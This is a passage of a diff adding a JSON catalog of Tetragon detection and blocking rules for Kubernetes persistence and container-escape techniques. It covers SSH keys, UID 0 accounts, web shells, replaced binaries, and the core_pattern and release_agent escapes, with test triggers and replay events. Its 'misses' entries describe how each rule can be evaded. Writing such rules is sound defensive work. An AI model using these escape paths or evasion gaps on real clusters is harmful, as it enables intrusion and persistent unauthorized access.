+       "process": "/usr/bin/bash",
+       "target": "/etc/cron.d/update",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "systemd-unit-write",
+   "title": "systemd unit written on a node",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1543.002"
+   ],
+   "why": "A unit file can make a program start with the node, as root, outside Kubernetes.",
+   "misses": [
+    "Unit files moved into place, because a rename is not a write.",
+    "User-level units under a home directory.",
+    "A container writing through a hostPath mount, where the path starts with the mount point."
+   ],
+   "false_positives": [
+    "Package upgrades, cloud-init and node bootstrap scripts.",
+    "Configuration management."
+   ],
+   "tune": "It is quietest on nodes built from images, where these files seldom change after boot.",
+   "trigger": "echo '# test' | sudo tee /etc/systemd/system/zz-test.service > /dev/null; sudo rm /etc/systemd/system/zz-test.service   # on a node",
+   "hook": "security_file_permission",
+   "no_enforce_reason": "It concerns the node itself, where package upgrades and the kubelet's installer write the same files.",
+   "variants": {
+    "audit": {
+     "file": "systemd-unit-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process writes to a file whose path starts with /etc/systemd/system/, /run/systemd/system/, /usr/lib/systemd/system/ or /lib/systemd/system/, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/tee",
+       "target": "/etc/systemd/system/metrics-helper.service",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a new service with a dull name"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/vim",
+       "target": "/usr/lib/systemd/system/cron.service",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "editing a shipped unit"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/lib/systemd/systemd",
+       "target": "/etc/systemd/system/kubelet.service",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "systemd loading a unit"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/host/etc/systemd/system/x.service",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "through a hostPath mount"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/root/.config/systemd/user/x.service",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a user-level unit"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "ssh-authorized-keys-write",
+   "title": "SSH authorized_keys changed",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1098.004"
+   ],
+   "why": "One added line gives lasting SSH access. The recipe matches the end of the path, so it covers every user and also the node's files seen through a hostPath mount.",
+   "misses": [
+    "A new file moved over the old one, because a rename is not a write.",
+    "Keys served by AuthorizedKeysCommand or stored in another configured file."
+   ],
+   "false_positives": [
+    "cloud-init and cloud guest agents that manage keys on nodes.",
+    "ssh-copy-id and configuration management."
+   ],
+   "tune": "Pods have almost no reason to touch this file. Start there.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'mkdir -p /tmp/t/.ssh && echo test > /tmp/t/.ssh/authorized_keys; rm -r /tmp/t'",
+   "hook": "security_file_permission",
+   "enforce_note": "The write fails with EPERM in the chosen namespace. Nodes are not affected. Writing with > still empties a file that exists: the truncation happens when the file is opened, before the write that is denied.",
+   "variants": {
+    "audit": {
+     "file": "ssh-authorized-keys-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process writes to a file whose path ends with /.ssh/authorized_keys or /.ssh/authorized_keys2, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/root/.ssh/authorized_keys",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "adding a key for root"
+      },
+      {
+       "event": "file_write",
+       "process": "/bin/busybox",
+       "target": "/host/home/ubuntu/.ssh/authorized_keys",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "from a pod to a node user, through a hostPath mount"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/sshd",
+       "target": "/root/.ssh/authorized_keys",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "sshd checking a login"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/ssh",
+       "target": "/root/.ssh/known_hosts",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "ssh remembering a server"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/root/.ssh/new",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "written under another name, then moved"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "ssh-authorized-keys-write.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process writes to a file whose path ends with /.ssh/authorized_keys or /.ssh/authorized_keys2, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/root/.ssh/authorized_keys",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "adding a key for root"
+      },
+      {
+       "event": "file_write",
+       "process": "/bin/busybox",
+       "target": "/host/home/ubuntu/.ssh/authorized_keys",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "from a pod to a node user, through a hostPath mount"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/sshd",
+       "target": "/root/.ssh/authorized_keys",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "sshd checking a login"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/ssh",
+       "target": "/root/.ssh/known_hosts",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "ssh remembering a server"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/root/.ssh/new",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "written under another name, then moved"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/root/.ssh/authorized_keys",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "local-account-change",
+   "title": "Local account files changed",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1136.001"
+   ],
+   "why": "A second user with ID 0 is a quiet back door. useradd does not write /etc/passwd itself: it writes /etc/passwd+ and renames it. The recipe lists both names.",
+   "misses": [
+    "Editors and sed -i, which write a temporary file under another name and rename it.",
+    "Accounts in LDAP or the cloud."
+   ],
+   "false_positives": [
+    "Images for arbitrary user IDs (common on OpenShift) that append a line to /etc/passwd on startup.",
+    "Package installs that create service users."
+   ],
+   "tune": "A read-only root filesystem stops this in containers.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'useradd cbtest && userdel cbtest'   # in a throwaway pod",
+   "hook": "security_file_permission",
+   "enforce_note": "Good for images that run as a fixed user. Check the startup scripts of OpenShift images first. A denied write can still leave a damaged file: a script that runs echo ... > /etc/passwd empties it, because truncation happens when the file is opened.",
+   "variants": {
+    "audit": {
+     "file": "local-account-change.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process writes to a file whose path is /etc/passwd, /etc/passwd+, /etc/shadow, /etc/shadow+, /etc/group or /etc/group+, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/passwd",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "echo appending a user with ID 0"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/sbin/useradd",
+       "target": "/etc/passwd+",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "useradd's real write"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/ls",
+       "target": "/etc/passwd",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "ls turning IDs into names"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/sed",
+       "target": "/etc/sedK2xPq1",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "sed -i writes a temporary file, then renames it"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "local-account-change.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process writes to a file whose path is /etc/passwd, /etc/passwd+, /etc/shadow, /etc/shadow+, /etc/group or /etc/group+, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/passwd",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "echo appending a user with ID 0"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/sbin/useradd",
+       "target": "/etc/passwd+",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "useradd's real write"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/ls",
+       "target": "/etc/passwd",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "ls turning IDs into names"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/sed",
+       "target": "/etc/sedK2xPq1",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "sed -i writes a temporary file, then renames it"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/passwd",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "web-root-write",
+   "title": "File written into the web root (web shell)",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1505.003"
+   ],
+   "why": "A web shell can be a single script file in a directory the server publishes. When the site comes with the image, nothing should write there later.",
+   "misses": [
+    "Directories outside these paths that the server also runs scripts from.",
+    "Files stored elsewhere first and then moved, which is how PHP usually handles uploads.",
+    "Changes made to the files in the image or the Git repository."
+   ],
+   "false_positives": [
+    "WordPress and similar systems updating themselves or caching pages.",
+    "Jobs that publish content into a shared volume."
+   ],
+   "tune": "List your own document root. For a CMS, match only the directories with code.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'echo test > /usr/share/nginx/html/zz-test.html; rm /usr/share/nginx/html/zz-test.html'",
+   "hook": "security_file_permission",
+   "enforce_note": "Right for sites that are part of the image. Not for a CMS that updates itself. Writing with > still empties a file that exists: the truncation happens when the file is opened, before the write that is denied.",
+   "variants": {
+    "audit": {
+     "file": "web-root-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process writes to a file whose path starts with /var/www/, /usr/share/nginx/html/ or /usr/local/apache2/htdocs/, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/var/www/html/wp-content/cache.php",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a script dropped through a vulnerable plugin"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/curl",
+       "target": "/usr/share/nginx/html/x.php",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "fetched straight into the web root"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/nginx",
+       "target": "/usr/share/nginx/html/index.html",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "serving the site"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/sbin/nginx",
+       "target": "/var/log/nginx/access.log",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "logging"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/tmp/phpA1b2C3",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "an upload saved in /tmp and then moved"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "web-root-write.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process writes to a file whose path starts with /var/www/, /usr/share/nginx/html/ or /usr/local/apache2/htdocs/, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/var/www/html/wp-content/cache.php",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a script dropped through a vulnerable plugin"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/curl",
+       "target": "/usr/share/nginx/html/x.php",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "fetched straight into the web root"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/nginx",
+       "target": "/usr/share/nginx/html/index.html",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "serving the site"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/sbin/nginx",
+       "target": "/var/log/nginx/access.log",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "logging"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/tmp/phpA1b2C3",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "an upload saved in /tmp and then moved"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/var/www/html/wp-content/cache.php",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "system-binary-write",
+   "title": "System program replaced or added",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1554",
+    "T1036.005"
+   ],
+   "why": "A changed ls or sshd can hide everything else, and a new program in /usr/bin looks as if it belongs there. As a rule, only package managers write to these directories.",
+   "misses": [
+    "A file written elsewhere and moved in, because a rename is not a write.",
+    "Changes to shared libraries under /lib and /usr/lib."
+   ],
+   "false_positives": [
+    "pip and npm install, which put scripts into /usr/local/bin.",
+    "Node bootstrap scripts and installers that copy a binary.",
+    "dnf 4 and yum on Fedora and RHEL. They are Python programs, and Tetragon names a script's interpreter, so their writes come from /usr/bin/python3.x and cannot be excluded by name."
+   ],
+   "tune": "A read-only root filesystem is the better fix. Use this for the containers that cannot have one.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'echo test > /usr/local/bin/zz-test; rm /usr/local/bin/zz-test'",
+   "hook": "security_file_permission",
+   "enforce_note": "The write fails with EPERM. It is limited to one namespace because the same rule on nodes would break upgrades. Writing with > still empties a file that exists: the truncation happens when the file is opened, before the write that is denied.",
+   "variants": {
+    "audit": {
+     "file": "system-binary-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running any binary other than /usr/bin/dpkg, /usr/bin/rpm, /usr/bin/dnf5, /usr/bin/microdnf and /sbin/apk writes to a file whose path starts with /bin/, /sbin/, /usr/bin/, /usr/sbin/, /usr/local/bin/ or /usr/local/sbin/, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/cp",
+       "target": "/usr/bin/ls",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "replacing ls"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/curl",
+       "target": "/usr/local/bin/kube-helper",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a new tool with a believable name"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/dpkg",
+       "target": "/usr/bin/jq.dpkg-new",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a package install"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "running a program is not writing it"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/cp",
+       "target": "/usr/lib/x86_64-linux-gnu/libc.so.6",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a library, not a program"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/curl",
+       "target": "/tmp/ls",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "downloaded to /tmp, then moved into /usr/bin"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "system-binary-write.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when a process running any binary other than /usr/bin/dpkg, /usr/bin/rpm, /usr/bin/dnf5, /usr/bin/microdnf and /sbin/apk writes to a file whose path starts with /bin/, /sbin/, /usr/bin/, /usr/sbin/, /usr/local/bin/ or /usr/local/sbin/, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/cp",
+       "target": "/usr/bin/ls",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "replacing ls"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/curl",
+       "target": "/usr/local/bin/kube-helper",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a new tool with a believable name"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/dpkg",
+       "target": "/usr/bin/jq.dpkg-new",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a package install"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "running a program is not writing it"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/cp",
+       "target": "/usr/lib/x86_64-linux-gnu/libc.so.6",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a library, not a program"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/curl",
+       "target": "/tmp/ls",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "downloaded to /tmp, then moved into /usr/bin"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/cp",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "mount-in-container",
+   "title": "Filesystem mounted from inside a container (escape)",
+   "tactic": "Privilege Escalation",
+   "techniques": [
+    "T1611"
+   ],
+   "why": "A privileged container can mount the node's disk and read or change everything on it. Ordinary workloads do not mount anything.",
+   "misses": [
+    "mount from util-linux 2.39 and later, which prefers the newer mount interface (fsopen, move_mount). Add the escape tools recipe, which sees the mount program start.",
+    "A purpose-built attack tool. Only the listed programs are matched.",
+    "Disks the pod already has through hostPath."
+   ],
+   "false_positives": [
+    "Storage sidecars and FUSE helpers that call mount.",
+    "Containers that build images."
+   ],
+   "tune": "The audit variant is limited to a namespace too: on the node, the kubelet runs mount for volumes and would flood you.",
+   "trigger": "kubectl exec -n prod deploy/web -- busybox mount -t tmpfs none /mnt   # fails without CAP_SYS_ADMIN, and the attempt is still seen",
+   "hook": "sys_mount",
+   "enforce_note": "mount fails with EPERM for the listed programs. The container runtime is not on the list, so pods still start.",
+   "variants": {
+    "audit": {
+     "file": "mount-in-container.audit.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running /bin/mount, /usr/bin/mount, /bin/busybox, /usr/bin/busybox, /usr/bin/nsenter, /usr/bin/unshare, /usr/bin/bash, /usr/bin/python3.11, /usr/bin/python3.12 or /usr/bin/python3.13 calls mount, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "syscall",
+       "process": "/usr/bin/mount",
+       "target": "sys_mount",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "mounting the node's disk from a privileged pod"
+      },
+      {
+       "event": "syscall",
+       "process": "/bin/busybox",
+       "target": "sys_mount",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the same on Alpine"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/runc",
+       "target": "sys_mount",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the runtime setting up the container"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/escape",
+       "target": "sys_mount",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a purpose-built tool"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/mount",
+       "target": "sys_move_mount",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the newer mount interface"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "mount-in-container.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when a process running /bin/mount, /usr/bin/mount, /bin/busybox, /usr/bin/busybox, /usr/bin/nsenter, /usr/bin/unshare, /usr/bin/bash, /usr/bin/python3.11, /usr/bin/python3.12 or /usr/bin/python3.13 calls mount, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "syscall",
+       "process": "/usr/bin/mount",
+       "target": "sys_mount",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "mounting the node's disk from a privileged pod"
+      },
+      {
+       "event": "syscall",
+       "process": "/bin/busybox",
+       "target": "sys_mount",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the same on Alpine"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/runc",
+       "target": "sys_mount",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the runtime setting up the container"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/escape",
+       "target": "sys_mount",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a purpose-built tool"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/mount",
+       "target": "sys_move_mount",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the newer mount interface"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/mount",
+       "target": "sys_mount",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "kernel-helper-write",
+   "title": "Kernel helper path overwritten (escape)",
+   "tactic": "Privilege Escalation",
+   "techniques": [
+    "T1611"
+   ],
+   "why": "Through most of these files the kernel can be told to run a program as root on the node, so one write from a privileged container is an escape. The last one, sysrq-trigger, can crash the node. Matching the end of the path also catches /proc mounted somewhere else.",
+   "misses": [
+    "Escapes through a kernel bug, the container runtime or a mounted socket.",
+    "A write made after the file was bind-mounted under another name."
+   ],
+   "false_positives": [
+    "Node tuning DaemonSets and crash-dump collectors that set core_pattern.",
+    "qemu-user-static, which registers emulators through binfmt_misc."
+   ],
+   "tune": "Expect a few hits while nodes boot and few after that.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'mkdir -p /tmp/t && echo > /tmp/t/release_agent; rm -r /tmp/t'   # matches by the end of the path, touches nothing real",
+   "hook": "security_file_permission",
+   "enforce_note": "Application namespaces have no business here. Keep node tuning in its own namespace.",
+   "variants": {
+    "audit": {
+     "file": "kernel-helper-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process writes to a file whose path ends with /sys/kernel/core_pattern, /sys/kernel/modprobe, /sys/kernel/uevent_helper, /release_agent, /binfmt_misc/register or /sysrq-trigger, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/proc/sys/kernel/core_pattern",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "pointing crash dumps at the attacker's program"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/dash",
+       "target": "/tmp/cgrp/release_agent",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the cgroup v1 release_agent escape"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/host/proc/sysrq-trigger",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "through the node's /proc"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/proc/sys/kernel/core_pattern",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "reading the setting"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/sbin/sysctl",
+       "target": "/proc/sys/net/core/somaxconn",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "ordinary network tuning"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.3.17:2375",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "escape through an open Docker daemon; see that recipe"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "kernel-helper-write.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process writes to a file whose path ends with /sys/kernel/core_pattern, /sys/kernel/modprobe, /sys/kernel/uevent_helper, /release_agent, /binfmt_misc/register or /sysrq-trigger, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/proc/sys/kernel/core_pattern",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "pointing crash dumps at the attacker's program"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/dash",
+       "target": "/tmp/cgrp/release_agent",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the cgroup v1 release_agent escape"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/host/proc/sysrq-trigger",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "through the node's /proc"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/proc/sys/kernel/core_pattern",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "reading the setting"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/sbin/sysctl",
+       "target": "/proc/sys/net/core/somaxconn",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "ordinary network tuning"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.3.17:2375",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "escape through an open Docker daemon; see that recipe"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/proc/sys/kernel/core_pattern",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "escape-tool-exec",
+   "title": "nsenter, unshare, chroot or mount started (escape tools)",
+   "tactic": "Privilege Escalation",
+   "techniques": [
+    "T1611"
+   ],
+   "why": "nsenter -t 1 steps from a privileged container that shares the node's process list straight onto the node, and chroot /host does the same for a mounted disk. unshare, capsh and mount are the usual preparation.",
+   "misses": [
+    "The system calls used directly by another program.",
+    "busybox versions of these tools, whose path is /bin/busybox."
+   ],
+   "false_positives": [
+    "Storage, network and tuning DaemonSets that use these tools by design.",
+    "kubectl debug sessions."
+   ],
+   "tune": "Limited to a namespace because nodes run mount and nsenter all day. Use it on application namespaces.",
+   "trigger": "kubectl exec -n prod deploy/web -- unshare --version",
+   "hook": "security_bprm_check",
+   "enforce_note": "Denies the tools in application namespaces. Leave storage and network namespaces out.",
+   "variants": {
+    "audit": {
+     "file": "escape-tool-exec.audit.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": null,
